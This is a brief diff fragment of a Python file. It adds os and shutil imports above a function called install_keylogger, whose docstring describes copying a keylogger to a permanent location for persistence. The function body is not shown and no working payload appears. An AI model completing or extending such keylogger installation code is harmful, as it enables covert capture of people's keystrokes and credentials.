@@ -1,5 +1,7 @@
 import subprocess
 import sys
+import os
+import shutil
 
 def install_keylogger():
     """Install the keylogger by copying it to a permanent location."""
